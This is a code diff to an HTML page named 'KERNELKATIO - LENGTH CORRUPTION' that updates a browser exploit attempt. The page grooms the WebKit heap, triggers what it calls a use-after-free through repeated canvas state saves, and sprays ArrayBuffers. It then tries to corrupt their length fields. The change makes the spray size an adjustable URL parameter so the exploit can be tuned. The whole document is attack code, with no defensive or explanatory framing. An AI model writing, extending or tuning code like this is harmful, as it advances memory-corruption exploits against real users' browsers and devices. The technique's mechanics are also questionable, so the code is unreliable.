@@ -2,7 +2,7 @@
 <html>
 <head>
     <meta charset="UTF-8">
-    <title>KERNELKATIO - LENGTH CORRUPTION v3.7</title>
+    <title>KERNELKATIO - LENGTH CORRUPTION v3.8</title>
     <style>
         body { background-color: #000; color: #0f0; font-family: monospace; padding: 20px; }
         h1 { font-size: 24px; }
@@ -12,7 +12,7 @@
     </style>
 </head>
 <body>
-    <h1>KERNELKATIO: LENGTH CORRUPTION v3.7</h1>
+    <h1 id="title">KERNELKATIO: LENGTH CORRUPTION v3.8</h1>
     <div id="status">Initiating WebKit Heap Groom...</div>
     <div id="log" class="log"></div>
 
@@ -29,19 +29,21 @@
 
         function triggerLengthCorruption() {
             try {
+                const urlParams = new URLSearchParams(window.location.search);
+                let targetSize = parseInt(urlParams.get('size')) || 728; 
+                
+                document.getElementById('title').innerText = `KERNELKATIO: LENGTH CORRUPTION (Size: ${targetSize})`;
+                log(`Starting with ArrayBuffer size: ${targetSize} bytes...`);
+
                 log("Creating UAF Target (Canvas)...");
                 let canvas = document.createElement('canvas');
                 let ctx = canvas.getContext('2d');
 
                 log("Triggering UAF (State Stack Overflow)...");
-                for (let i = 0; i < 11; i++) { 
-                    ctx.save(); 
-                }
+                for (let i = 0; i < 11; i++) { ctx.save(); }
                 
-                log("Spraying ArrayBuffers with specific size (728 bytes)...");
+                log("Spraying ArrayBuffers...");
                 let spray = [];
-                let targetSize = 728; 
-                
                 for (let i = 0; i < 500; i++) { 
                     let ab = new ArrayBuffer(targetSize);
                     let view = new Uint32Array(ab);
@@ -50,8 +52,7 @@
                     spray.push(ab);
                 }
                 
-                log("Attempting to corrupt ArrayBuffer length via Canvas properties...");
-                
+                log("Attempting to corrupt ArrayBuffer length...");
                 for (let i = 0; i < spray.length; i++) {
                     ctx.lineWidth = 0x7FFFFFFF; 
                     ctx.globalAlpha = 0.99999;
@@ -72,7 +73,7 @@
                 }
 
                 if (!corrupted) {
-                    log(`[CORRUPTION-FAIL] All ArrayBuffers retained their original size.`, true);
+                    log(`[CORRUPTION-FAIL] All ArrayBuffers retained original size (${targetSize}).`, true);
                 }
 
             } catch (e) { 
